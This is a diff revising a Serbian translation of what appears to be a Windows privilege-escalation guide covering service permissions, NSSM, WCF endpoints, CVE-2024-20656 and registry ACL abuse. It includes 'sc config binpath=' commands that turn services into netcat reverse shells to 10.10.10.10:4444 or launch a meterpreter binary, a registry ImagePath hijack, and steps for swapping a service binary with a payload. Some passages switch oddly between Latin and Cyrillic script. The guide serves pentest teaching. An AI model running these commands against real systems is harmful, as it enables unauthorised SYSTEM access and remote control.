+Aplikacija koja automatski otvara projekte iz direktorijuma za preuzimanje u koji korisnik sa nižim privilegijama može da upisuje prelazi granicu poverenja prema ulaznim podacima pod nalogom koji obavlja uvoz. Proverite **tačnu putanju na koju je moguće upisivati**, proces ili zadatak koji je otvara, njegov efektivni identitet i verziju parsera. [Raniji problem pri otvaranju i obnavljanju Ghidra projekata](https://github.com/NationalSecurityAgency/ghidra/issues/71) omogućavao je XML spoljne entitete u metapodacima projekta; mrežni entitet na Windowsu mogao je da izazove autentifikaciju sa naloga koji obavlja uvoz ako to [pravila za odlazni SMB i NTLM](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) dozvoljavaju. To je naznaka izlaganja akreditiva, a ne neposredan administratorski pristup: odgovor mora biti upotrebljiv kroz zasebnu putanju za koju postoji ovlašćenje ili koja je ranjiva, a aktuelne verzije treba proceniti prema tome da li je odgovarajuća zakrpa zaista primenjena. Ne otvarajte namenski pripremljen projekat tokom pasivnog popisivanja; pregledajte tok uvoza i ACL-ove.
 
-## Servisi
+## <span class="translation-source-anchor" id="services"></span>Servisi
 
-Pravo [`SC_MANAGER_CREATE_SERVICE`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) na objektu Service Control Manager (SCM) odvojeno je od prava nad postojećim servisom. Uspešan, samo za čitanje, zahtev za pristup [`OpenSCManager`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) za to pravo ukazuje na nešto što treba proveriti, ali nije dokaz da se novi servis može pokrenuti. [`CreateService` vraća handle](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew) sa pristupom servisu zatraženim prilikom kreiranja; kasnije ponovno otvaranje servisa pokreće zasebnu proveru pristupa i može da ne uspe čak i kada bi mogao da se iskoristi prvobitni handle. Zasebno proverite efektivni lokalni ili udaljeni token, dodeljena prava handle-a, nalog servisa, pravila pokretanja i putanju do izvršne datoteke. Nemojte kreirati ni pokretati servis tokom pasivne enumeracije.
+Pravo [`SC_MANAGER_CREATE_SERVICE` objekta Service Control Manager (SCM)](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) odvojeno je od prava nad postojećim servisom. Uspešan zahtev za pristup [`OpenSCManager` tom pravu samo za čitanje](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) jeste razlog za dalju proveru, a ne dokaz da novi servis može da se pokrene. [`CreateService` vraća handle](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew) sa pravima pristupa servisu zatraženim pri kreiranju; kasnije ponovno otvaranje servisa podrazumeva zasebnu proveru pristupa i može da ne uspe čak i kada bi prvobitni handle mogao da se koristi. Zasebno proverite efektivni lokalni ili udaljeni token, dodeljena prava handle-a, nalog servisa, pravila pokretanja i putanju izvršne datoteke. Ne kreirajte i ne pokrećite servis tokom pasivnog popisivanja.
 
-Kod udaljenog puta instalacije servisa, povežite ta SCM prava sa deljenim resursom na ciljnom sistemu u koji može da piše **isti mrežni nalog**, njegovim osnovnim NTFS ACL-om i lokalnom putanjom do izvršne datoteke koju nalog servisa može da pokrene. Nalog koji nije administratorski može preći ovu granicu ako postoje neuobičajeno široka SCM prava i putanja za postavljanje datoteke; administrativni deljeni resurs nije neophodan uslov. Samo pristup za pisanje u deljeni resurs ili samo mogućnost kreiranja servisa u SCM-u ne dokazuju da novi servis može da se pokrene pod identitetom viših privilegija.
+Za putanju instalacije servisa na udaljenom sistemu, povežite ta SCM prava sa deljenim resursom na ciljnom sistemu u koji **ista mrežna prijava** može da upisuje, njegovim osnovnim NTFS ACL-om i lokalnom putanjom izvršne datoteke koju nalog servisa može da pokrene. Nalog koji nije administratorski može da pređe ovu granicu ako postoje i neuobičajeno široka SCM prava i putanja za postavljanje datoteke; administratorski deljeni resurs nije neophodan preduslov. Sam pristup za upis u deljeni resurs, ili sama mogućnost kreiranja servisa preko SCM-a, ne dokazuju da novi servis može da se pokrene pod identitetom sa višim privilegijama.
 
-Postojeći servis može da pozove pomoćnu izvršnu datoteku pri pokretanju, gašenju ili drugom događaju u životnom ciklusu, čak i kada te datoteke nema u njegovom `ImagePath`-u. Ako se ime pomoćne datoteke razrešava u direktorijum u koji može da piše korisnik sa nižim privilegijama, a servis radi pod identitetom viših privilegija, nedostajuća pomoćna datoteka može biti kandidat za uslovnu zamenu. Potvrdite **stvarni kod servisa ili dokumentovano pozivanje pomoćne datoteke**, razrešenu putanju do izvršne datoteke i redosled pretrage, prava za kreiranje direktorijuma, identitet servisa i postojanje dostupnog okidača životnog ciklusa. Direktorijum servisa u koji može da se piše ili sama nedostajuća datoteka ne dokazuju da servis učitava tu datoteku; pasivnim pregledom ne treba pokretati ni zaustavljati servis.
+Postojeći servis može da poziva pomoćnu izvršnu datoteku pri pokretanju, gašenju ili drugom događaju životnog ciklusa, čak i kada taj pomoćni program nije naveden u njegovom `ImagePath`. Ako se ime pomoćnog programa razrešava u direktorijum u koji korisnik sa nižim privilegijama može da upisuje, a servis radi pod identitetom sa višim privilegijama, nedostajuća pomoćna datoteka je potencijalni kandidat za zamenu pod određenim uslovima. Potvrdite **stvarni kod servisa ili dokumentovani poziv pomoćnog programa**, razrešenu putanju izvršne datoteke i redosled pretrage, prava za kreiranje u direktorijumu, identitet servisa i dostupan okidač životnog ciklusa. Direktorijum servisa u koji je moguće upisivati ili sama nedostajuća datoteka ne dokazuju da servis učitava tu datoteku; pasivni pregled ne treba da pokreće ni zaustavlja servis.
 
-Za postojeći servis, [`SERVICE_START` omogućava prosleđivanje argumenata funkciji `StartService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); to se razlikuje od prava [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights). Pregledajte kod servisa ili dokumentovani interfejs pre nego što pristup pokretanju smatrate nečim više od prava za upravljanje. Ako koristi argument koji bira pozivalac kao putanju do datoteke evidencije ili izvoza, proverite identitet servisa, tačan tok od argumenta do upisa, ograničenja putanje i dozvole nad **kreiranom datotekom**. Upis u zaštićeni direktorijum može dovesti do eskalacije samo ako postoji zaseban privilegovani potrošač ili učitavač koji prihvata tu datoteku; sama mogućnost pisanja u datoteku evidencije ili pravo pokretanja nisu dovoljni. Pasivni inventar ne treba da pokreće servis niti da kreira probnu datoteku.
+Za postojeći servis, [`SERVICE_START` omogućava prosleđivanje argumenata u `StartService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); to se razlikuje od [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights). Pregledajte kod servisa ili njegov dokumentovani interfejs pre nego što pristup za pokretanje protumačite kao nešto više od prava upravljanja. Ako servis koristi argument koji bira pozivalac kao putanju za evidenciju ili izvoz, proverite identitet servisa, tačan tok od argumenta do upisa, ograničenja putanje i dozvole **kreirane datoteke**. Upis u zaštićeni direktorijum može da dovede do eskalacije samo ako postoji zaseban privilegovani proces koji koristi ili učitava tu datoteku; sama mogućnost upisa u evidenciju ili pravo pokretanja nisu dovoljni. Pasivno popisivanje ne treba da pokreće servis niti da kreira probnu datoteku.
 
-Kod nadzornog agenta NSClient++, čitljiva datoteka `nsclient.ini` ukazuje na nešto što treba proveriti u konfiguraciji: u njoj mogu biti веб-акредитиви, док `boot.ini` може да преусмери конфигурацију на другу локацију. Proverite stvarni nalog servisa, WEB listener i pravila pristupa, kao i to da li autentifikovana uloga može da menja podešavanja ili skripte. Privilegovano izvršavanje dodatno zahteva `CheckExternalScripts` (ili drugi omogućen put izvršavanja), efektivno pravo za registrovanje ili izmenu komande i okidač koji je pokreće pod identitetom servisa. Listener ograničen samo na loopback i dalje može biti dostupan lokalnom korisniku, ali sama putanja do datoteke, lozinka ili listener ne dokazuju postojanje tih prava. Pregledajte metapodatke i dozvole bez prikazivanja tajni ili pozivanja web API-ja tokom pasivne enumeracije. Pogledajte [raspored datoteka NSClient++](https://nsclient.org/docs/concepts/file-layout/), [bezbednosne smernice za web i skripte](https://nsclient.org/docs/setup/securing/) i [konfiguraciju eksternih skripti](https://nsclient.org/docs/reference/check/CheckExternalScripts/).
+Kod NSClient++ agenta za nadzor, čitljiv `nsclient.ini` je **razlog za pregled konfiguracije**: može da sadrži veb akreditive, dok `boot.ini` može da preusmeri konfiguraciju na drugo mesto. Proverite stvarni nalog servisa, WEB listener i pravila pristupa, kao i to da li autentifikovana uloga može da menja podešavanja ili skripte. Izvršavanje sa povišenim privilegijama dodatno zahteva `CheckExternalScripts` (ili drugu omogućenu putanju izvršavanja), efektivno pravo za registrovanje ili izmenu komande i okidač koji je pokreće pod identitetom servisa. Listener ograničen na loopback i dalje može biti dostupan lokalnom korisniku, ali sama putanja datoteke, lozinka ili listener ne dokazuju postojanje tih prava. Tokom pasivnog popisivanja pregledajte metapodatke i dozvole bez prikazivanja tajni ili pozivanja veb API-ja. Pogledajte [raspored datoteka NSClient++-a](https://nsclient.org/docs/concepts/file-layout/), [smernice za bezbednost veba i skripti](https://nsclient.org/docs/setup/securing/) i [konfiguraciju spoljnih skripti](https://nsclient.org/docs/reference/check/CheckExternalScripts/).
 
-Za servis čiji je `ImagePath` `nssm.exe`, pregledajte stvarni nalog pod kojim se servis pokreće i njegovu vrednost `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application`: [NSSM tamo čuva podređenu aplikaciju](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), dok je `AppDirectory` njegov konfigurisani radni direktorijum. Proverite podređenu izvršnu datoteku i ACL-ove nad njenim nadređenim direktorijumima pre nego što dozvole omotača smatrate celom granicom servisa. Lokalna WCF ili SOAP krajnja tačka koju izlaže ta podređena aplikacija zaseban je pokazatelj za proveru: potvrdite da joj korisnik sa nižim privilegijama može pristupiti, da tačna operacija prihvata njegov ulaz i da podređena aplikacija servisa izvršava nesigurnu operaciju pod identitetom viših privilegija. Nalog servisa, URL krajnje tačke ili putanja u koju može da se piše sami po sebi ne dokazuju eskalaciju; nemojte pozivati operacije servisa tokom pasivne enumeracije.
+Za servis čiji je `ImagePath` `nssm.exe`, pregledajte stvarni nalog pod kojim se servis izvršava i njegovu vrednost `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application`: [NSSM tu čuva podređenu aplikaciju](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h), dok je `AppDirectory` njen konfigurisani radni direktorijum. Proverite ACL-ove podređene izvršne datoteke i njenog nadređenog direktorijuma pre nego što dozvole omotača protumačite kao celokupnu bezbednosnu granicu servisa. Lokalna WCF ili SOAP krajnja tačka koju izlaže ta podređena aplikacija zaseban je razlog za proveru: potvrdite da je listener dostupan korisniku sa nižim privilegijama, da tačno određena operacija prihvata njegov ulaz i da podređena aplikacija servisa izvršava nebezbednu operaciju pod identitetom sa višim privilegijama. Sam nalog servisa, URL krajnje tačke ili putanja u koju je moguće upisivati ne dokazuju eskalaciju; izbegavajte pozivanje operacija servisa tokom pasivnog popisivanja.
 
-Kod prilagođene WCF operacije, pratite string koji kontroliše pozivalac do bilo kog PowerShell runspace-a. [`Pipeline.Commands.AddScript` dodaje tekst skripte](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), a [`Pipeline.Invoke` pokreće pipeline](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). [`netTcpBinding` sa akreditivima Windows transporta](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) autentifikuje klijenta, ali se zasebno moraju proveriti ovlašćenja za pozivanje **konkretne** operacije i efektivni identitet runspace-a. Putanja od ulaza koji obezbeđuje pozivalac sa nižim privilegijama do `AddScript`-a pod identitetom servisa sa višim privilegijama predstavlja granicu izvršavanja koda; port koji sluša, autentifikovani klijent ili neiskorišćena metoda u nepovezanom assembly-ju sami po sebi nisu dokaz. Statički pregledajte instalirani servis, ugovor, ovlašćenja i podešavanja impersonacije, bez pozivanja krajnje tačke tokom enumeracije.
+Za prilagođenu WCF operaciju, pratite tok niske koju kontroliše pozivalac do bilo kog PowerShell runspace-a. [`Pipeline.Commands.AddScript` dodaje tekst skripte](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), a [`Pipeline.Invoke` izvršava pipeline](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). [`netTcpBinding` sa Windows transportnim akreditivima](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) autentifikuje klijenta, ali ovlašćenje za pozivanje te **konkretne** operacije i efektivni identitet runspace-a moraju se proveriti zasebno. Putanja od ulaza pozivaoca sa nižim privilegijama do `AddScript` pod identitetom servisa sa višim privilegijama predstavlja granicu izvršavanja koda; sam port na kojem se osluškuje, autentifikovani klijent ili nekorišćeni metod u nepovezanom sklopu nisu dokaz. Statički pregledajte instalirani servis, ugovor, autorizaciju i podešavanja impersonacije, bez pozivanja krajnje tačke tokom popisivanja.
 
-Service Triggers omogućavaju Windows-u da pokrene servis kada se ispune određeni uslovi (aktivnost imenovane cevi/RPC krajnje tačke, ETW događaji, dostupnost IP-a, priključenje uređaja, osvežavanje GPO-a itd.). Često možete pokrenuti privilegovane servise aktiviranjem njihovih okidača čak i bez prava SERVICE_START. Tehnike enumeracije i aktivacije nalaze se ovde:
+Okidači servisa omogućavaju Windowsu da pokrene servis kada se ispune određeni uslovi (aktivnost imenovane cevi/RPC krajnje tačke, ETW događaji, dostupnost IP adrese, priključivanje uređaja, osvežavanje GPO-a itd.). Čak i bez prava SERVICE_START često možete pokrenuti privilegovane servise aktiviranjem njihovih okidača. Tehnike popisivanja i aktiviranja pogledajte ovde:
 
 -
 {{#ref}}
 service-triggers.md
 {{#endref}}
 
-### Visual Studio dijagnostički servis za prikupljanje podataka
+### <span class="translation-source-anchor" id="visual-studio-dijagnostički-servis-za-prikupljanje-podataka"></span><span class="translation-source-anchor" id="visual-studio-diagnostic-collector-service"></span>Dijagnostički servis Visual Studio-a
 
-Visual Studio instalacije sa C/C++ alatima mogu da sadrže `VSStandardCollectorService150`, dijagnostički servis podešen da se pokreće kao `LocalSystem`. U napadu [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) korišćeni su junction i race uslov sa object-manager link-om radi preusmeravanja resetovanja DACL-a servisa. Demonstrirana eskalacija zahtevala je i upotrebljivu putanju za popravku MSI-ja preko Visual Studio Setup WMI Provider-a, kao i cilj `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe`. Komponenta je ispravljena u januaru 2024.
+Instalacije Visual Studio-a sa C/C++ alatima mogu da sadrže `VSStandardCollectorService150`, dijagnostički servis konfigurisan da radi kao `LocalSystem`. [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/) koristio je trku sa junction-om i vezom upravljača objekata za preusmeravanje resetovanja DACL-a servisa. Demonstrirana eskalacija takođe je zahtevala upotrebljivu putanju za MSI popravku komponente Visual Studio Setup WMI Provider i njenu ciljnu lokaciju `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe`. Komponenta je ispravljena u januaru 2024.
 
-Za pasivnu trijažu pregledajte nalog i putanju binarne datoteke tog servisa, proverite da li postoji putanja do Setup WMI kompajlera i utvrdite da li je instalirana komponenta zakrpljena. Unos servisa, verzija Visual Studio proizvoda ili kompajlerska datoteka sami po sebi ne dokazuju da je sistem ranjiv. Pregled ne zahteva pokretanje servisa niti izvršavanje popravke.
+Za pasivnu početnu procenu pregledajte nalog i putanju binarne datoteke tog servisa, proverite da li postoji putanja do kompajlera komponente Setup WMI i potvrdite status zakrpe instalirane komponente. Sam zapis o servisu, verzija proizvoda Visual Studio ili datoteka kompajlera ne dokazuju da je sistem ranjiv. Za pregled nije potrebno pokretati servis niti postupak popravke.
 
-Nabavite listu servisa:
+Pribavite listu servisa:
 
 ```bash
 net start
@@ -737,21 +737,21 @@ sc query
 Get-Service
 ```
 
-### Dozvole
+### <span class="translation-source-anchor" id="permissions"></span>Dozvole
 
-Možete koristiti **sc** da biste dobili informacije o servisu.
+Možete koristiti **sc** da dobijete informacije o servisu.
 
 ```bash
 sc qc <service_name>
 ```
 
-Preporučuje se da imate binarni fajl **accesschk** iz paketa _Sysinternals_ kako biste proverili potreban nivo privilegija za svaku uslugu.
+Preporučuje se da imate binarnu datoteku **accesschk** iz paketa _Sysinternals_ kako biste proverili potreban nivo privilegija za svaki servis.
 
 ```bash
 accesschk.exe -ucqv <Service_Name> #Check rights for different groups
 ```
 
-Preporučuje se da proverite da li grupa „Authenticated Users“ može da menja neki servis:
+Preporučuje se da proverite da li „Authenticated Users“ mogu da izmene bilo koju uslugu:
 
 ```bash
 accesschk.exe -uwcqv "Authenticated Users" * /accepteula
@@ -760,33 +760,33 @@ accesschk.exe -uwcqv "BUILTIN\Users" * /accepteula 2>nul
 accesschk.exe -uwcqv "Todos" * /accepteula ::Spanish version
 ```
 
-[Ovde možete da preuzmete accesschk.exe za XP](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
+[Možete preuzeti accesschk.exe za XP ovde](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
 
-### Omogućite servis
+### <span class="translation-source-anchor" id="omogućite-servis"></span><span class="translation-source-anchor" id="enable-service"></span>Omogućavanje servisa
 
-Ako dobijate ovu grešku (na primer, sa SSDPSRV):
+Ako dobijete ovu grešku (na primer, za SSDPSRV):
 
 _Došlo je do sistemske greške 1058._\
-_Usluga se ne može pokrenuti jer je onemogućena ili zato što uz nju nije povezan nijedan omogućen uređaj._
+_Servis ne može da se pokrene, bilo zato što je onemogućen, bilo zato što nema povezanih uređaja koji su omogućeni._
 
-Možete je omogućiti pomoću
+Možete ga omogućiti pomoću
 
 ```bash
 sc config SSDPSRV start= demand
 sc config SSDPSRV obj= ".\LocalSystem" password= ""
 ```
 
-**Imajte na umu da servis upnphost zavisi od SSDPSRV-a da bi radio (za XP SP1)**
+**Imajte u vidu da servis upnphost zavisi od SSDPSRV da bi radio (za XP SP1)**
 
-**Još jedno zaobilazno rešenje** ovog problema je pokretanje:
+**Još jedno zaobilazno rešenje** za ovaj problem jeste pokretanje:
 
 ```
 sc.exe config usosvc start= auto
 ```
 
-### **Izmena putanje binarne datoteke servisa**
+### <span class="translation-source-anchor" id="izmena-putanje-binarne-datoteke-servisa"></span><span class="translation-source-anchor" id="modify-service-binary-path"></span>**Izmena putanje do izvršne datoteke servisa**
 
-U scenariju u kojem grupa „Authenticated users“ ima dozvolu **SERVICE_ALL_ACCESS** nad servisom, moguće je izmeniti izvršnu binarnu datoteku servisa. Da biste izmenili i izvršili **sc**:
+U slučaju kada grupa „Authenticated users“ ima dozvolu **SERVICE_ALL_ACCESS** nad servisom, moguće je izmeniti putanju do izvršne datoteke tog servisa. Za izmenu i izvršavanje koristite **sc**:
 
 ```bash
 sc config <Service_Name> binpath= "C:\nc.exe -nv 127.0.0.1 9988 -e C:\WINDOWS\System32\cmd.exe"
@@ -796,29 +796,29 @@ sc config <Service_Name> binpath= "cmd \c C:\Users\nc.exe 10.10.10.10 4444 -e cm
 sc config SSDPSRV binpath= "C:\Documents and Settings\PEPE\meter443.exe"
 ```
 
-### Ponovno pokretanje servisa
+### <span class="translation-source-anchor" id="restart-service"></span>Ponovno pokretanje servisa
 
 ```bash
 wmic service NAMEOFSERVICE call startservice
 net stop [service name] && net start [service name]
 ```
 
-Privilegije se mogu eskalirati putem različitih dozvola:
+Privilegije se mogu povećati zahvaljujući različitim dozvolama:
 
-- **SERVICE_CHANGE_CONFIG**: Omogućava ponovnu konfiguraciju binarne datoteke servisa.
-- **WRITE_DAC**: Omogućava ponovnu konfiguraciju dozvola, što omogućava promenu konfiguracija servisa.
-- **WRITE_OWNER**: Omogućava preuzimanje vlasništva i ponovnu konfiguraciju dozvola.
-- **GENERIC_WRITE**: Nasleđuje mogućnost promene konfiguracija servisa.
-- **GENERIC_ALL**: Takođe nasleđuje mogućnost promene konfiguracija servisa.
+- **SERVICE_CHANGE_CONFIG**: Omogućava promenu konfiguracije izvršne datoteke servisa.
+- **WRITE_DAC**: Omogućava promenu dozvola, što zatim omogućava promenu konfiguracije servisa.
+- **WRITE_OWNER**: Omogućava preuzimanje vlasništva i promenu dozvola.
+- **GENERIC_WRITE**: Uključuje mogućnost promene konfiguracije servisa.
+- **GENERIC_ALL**: Takođe uključuje mogućnost promene konfiguracije servisa.
 
 Za otkrivanje i iskorišćavanje ove ranjivosti može se koristiti _exploit/windows/local/service_permissions_.
 
-### Slabe dozvole nad binarnim datotekama servisa
+### <span class="translation-source-anchor" id="slabe-dozvole-nad-binarnim-datotekama-servisa"></span><span class="translation-source-anchor" id="services-binaries-weak-permissions"></span>Slabe dozvole nad izvršnim datotekama servisa
 
-Ako se servis izvršava kao **`LocalSystem`**, **`LocalService`**, **`NetworkService`** ili privilegovani domenski nalog, ali **korisnici s niskim privilegijama mogu da menjaju EXE servisa ili njegovu nadređenu fasciklu**, servis se često može preuzeti **zamenom binarne datoteke i ponovnim pokretanjem servisa**.
+Ako se servis izvršava pod nalogom **`LocalSystem`**, **`LocalService`**, **`NetworkService`** ili privilegovanim domenskim nalogom, ali **korisnici sa niskim privilegijama mogu da izmene EXE datoteku servisa ili njen nadređeni direktorijum**, servis se često može preuzeti **zamenom izvršne datoteke i ponovnim pokretanjem servisa**.
 
-**Proverite da li možete da menjate binarnu datoteku koju servis izvršava** ili da li imate **dozvole za pisanje u fasciklu** u kojoj se binarna datoteka nalazi ([**DLL Hijacking**](dll-hijacking/index.html))**.**\
-Sve binarne datoteke koje servis izvršava možete da dobijete pomoću **wmic** (ne u system32), a svoje dozvole možete da proverite pomoću **icacls**:
+**Proverite da li možete da izmenite izvršnu datoteku koju servis pokreće** ili imate **dozvolu za pisanje u direktorijumu** u kom se ona nalazi ([**DLL Hijacking**](dll-hijacking/index.html))**.**\
+Pomoću **wmic** (nije u system32) možete dobiti spisak svih izvršnih datoteka koje servisi pokreću, a svoje dozvole proveriti pomoću **icacls**:
 
 ```bash
 for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> %temp%\perm.txt
@@ -826,7 +826,7 @@ for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^
 for /f eol^=^"^ delims^=^" %a in (%temp%\perm.txt) do cmd.exe /c icacls "%a" 2>nul | findstr "(M) (F) :\"
 ```
 
-Možete koristiti i **sc** i **icacls**:
+Takođe možete koristiti **sc** i **icacls**:
 
 ```bash
 sc qc <service_name>
@@ -837,11 +837,11 @@ FOR /F "tokens=2 delims= " %i in (C:\Temp\Servicenames.txt) DO @echo %i >> C:\Te
 FOR /F %i in (C:\Temp\services.txt) DO @sc qc %i | findstr "BINARY_PATH_NAME" >> C:\Temp\path.txt
 ```
 
-Potražite opasne ACL-ove dodeljene grupama **`Everyone`**, **`BUILTIN\Users`** ili **`Authenticated Users`**, naročito dozvole **`(F)`**, **`(M)`** ili **`(W)`** nad izvršnom datotekom servisa ili direktorijumom u kom se ona nalazi. Praktičan postupak zloupotrebe:<sup>[[27]](#references)</sup>
+Potražite opasne ACL-ove dodeljene grupama **`Everyone`**, **`BUILTIN\Users`** ili **`Authenticated Users`**, posebno dozvole **`(F)`**, **`(M)`** ili **`(W)`** nad izvršnom datotekom servisa ili direktorijumom u kojem se ona nalazi. Praktičan postupak zloupotrebe je sledeći:<sup>[[27]](#references)</sup>
 
-1. Potvrdite nalog servisa i putanju do izvršne datoteke pomoću `sc qc <service_name>`.
-2. Potvrdite da li u izvršnu datoteku može da se upisuje pomoću `icacls <path>`.
-3. Zamenite binarnu datoteku servisa payload-om ili važećom zlonamernom binarnom datotekom servisa.
+1. Potvrdite nalog pod kojim servis radi i putanju do izvršne datoteke pomoću `sc qc <service_name>`.
+2. Potvrdite da je u binarnu datoteku moguće upisivati pomoću `icacls <path>`.
+3. Zamenite binarnu datoteku servisa payloadom ili važećom zlonamernom binarnom datotekom servisa.
 4. Ponovo pokrenite servis pomoću `sc stop <service_name> && sc start <service_name>` (ili sačekajte ponovno pokretanje sistema / okidač servisa).
 
 Korisne automatizovane provere:<sup>[[28]](#references)</sup>
@@ -855,12 +855,12 @@ SharpUp.exe audit ModifiableServiceBinaries
 Invoke-PrivescCheck -Extended -Audit
 ```
 
-> Ako usluga ne dozvoljava običnom korisniku da je ponovo pokrene, proverite da li se automatski pokreće pri podizanju sistema, da li ima podešenu akciju pri otkazu koja je ponovo pokreće ili može posredno da je pokrene aplikacija koja je koristi.
+> Ако сервис не дозвољава обичном кориснику да га поново покрене, проверите да ли се аутоматски покреће при подизању система, да ли има радњу у случају отказа која га поново покреће или га апликација која га користи може посредно активирати.
 
-### Dozvole za izmenu registra usluga
+### <span class="translation-source-anchor" id="dozvole-za-izmenu-registra-usluga"></span><span class="translation-source-anchor" id="services-registry-modify-permissions"></span>Дозволе за измену уноса сервиса у регистру
 
-Trebalo bi da proverite da li možete da izmenite neki registar usluge.\
-Možete da **proverite** svoje **dozvole** nad **registrom** usluge na sledeći način:
+Треба да проверите да ли можете да измените било који унос сервиса у регистру.\
+Можете да **проверите** своје **дозволе** над **уносом сервиса у регистру** овако:
 
 ```bash
 reg query hklm\System\CurrentControlSet\Services /s /v imagepath #Get the binary paths of the services
@@ -871,43 +871,43 @@ for /f %a in ('reg query hklm\system\currentcontrolset\services') do del %temp%\
 get-acl HKLM:\System\CurrentControlSet\services\* | Format-List * | findstr /i "<Username> Users Path Everyone"
 ```
 
-Originalni test dozvola glasio je:
+Prvobitni test dozvola bio je formulisan ovako:
 
-Treba proveriti da li **Authenticated Users** ili **NT AUTHORITY\INTERACTIVE** imaju dozvole `FullControl`. Ako ih imaju, može se izmeniti binarna datoteka koju servis izvršava.
+Treba proveriti da li **Authenticated Users** ili **NT AUTHORITY\INTERACTIVE** imaju `FullControl` dozvole. Ako ih imaju, binarna datoteka koju servis izvršava može se izmeniti.
 
-Proverite da li **Authenticated Users** ili **NT AUTHORITY\INTERACTIVE** imaju dozvole za upis u registar za određeni ključ servisa. Sam unos ACL-a ne dokazuje da je pristup efektivan: važni su unosi za odbijanje, trenutni token i nasleđene dozvole. Prava nad ključem registra razlikuju se od prava `SERVICE_CHANGE_CONFIG` i `SERVICE_START` nad objektom servisa. Za eskalaciju su takođe potrebni upotrebljivo polje konfiguracije servisa, način da se servis pokrene i identitet servisa sa većim privilegijama. Pogledajte Microsoft reference za [registry-key rights](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) i [service access-rights reference](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights).
+Proverite da li **Authenticated Users** ili **NT AUTHORITY\INTERACTIVE** imaju dozvole za upis u ključ registra određenog servisa. Sam ACL unos ne dokazuje da pristup zaista postoji: važni su unosi koji zabranjuju pristup, trenutni token i nasleđene dozvole. Prava nad ključem registra odvojena su od prava `SERVICE_CHANGE_CONFIG` i `SERVICE_START` nad objektom servisa. Za eskalaciju su takođe potrebni polje konfiguracije servisa koje se može iskoristiti, način da se servis pokrene i identitet pod kojim servis radi, a koji ima veće privilegije. Pogledajte Microsoftovu [referencu za prava nad ključevima registra](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) i [referencu za prava pristupa servisu](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights).
 
-Da biste promenili putanju binarne datoteke koja se izvršava:
+Da biste promenili Path binarne datoteke koja se izvršava:
 
 ```bash
 reg add HKLM\SYSTEM\CurrentControlSet\services\<service_name> /v ImagePath /t REG_EXPAND_SZ /d C:\path\new\binary /f
 ```
 
-### Trka sa simboličkim linkom u registru do proizvoljnog upisa vrednosti u HKLM (ATConfig)
+### <span class="translation-source-anchor" id="trka-sa-simboličkim-linkom-u-registru-do-proizvoljnog-upisa-vrednosti-u-hklm-atconfig"></span><span class="translation-source-anchor" id="registry-symlink-race-to-arbitrary-hklm-value-write-atconfig"></span>Trka sa simboličkom vezom u registru za proizvoljan upis vrednosti u HKLM (ATConfig)
 
-Neke Windows funkcije pristupačnosti kreiraju ključeve **ATConfig** za svakog korisnika, koje proces **SYSTEM** kasnije kopira u ključ sesije u HKLM-u. Trka pri korišćenju **simboličkog linka u registru** može da preusmeri taj privilegovani upis na **bilo koju putanju u HKLM-u**, čime se dobija mogućnost proizvoljnog **upisa vrednosti** u HKLM.<sup>[[18]](#references)</sup>
+Neke Windows funkcije pristupačnosti kreiraju **ATConfig** ključeve za pojedinačne korisnike, koje proces sa privilegijama **SYSTEM** kasnije kopira u ključ sesije u HKLM-u. **Trka sa simboličkom vezom** u registru može da preusmeri taj privilegovani upis na **bilo koju putanju u HKLM-u**, čime se dobija mogućnost proizvoljnog **upisa vrednosti** u HKLM.<sup>[[18]](#references)</sup>
 
-Lokacije ključeva (primer: tastatura na ekranu `osk`):
+Lokacije ključeva (primer: Tastatura na ekranu `osk`):
 
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` navodi instalirane funkcije pristupačnosti.
-- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` čuva konfiguraciju koju kontroliše korisnik.
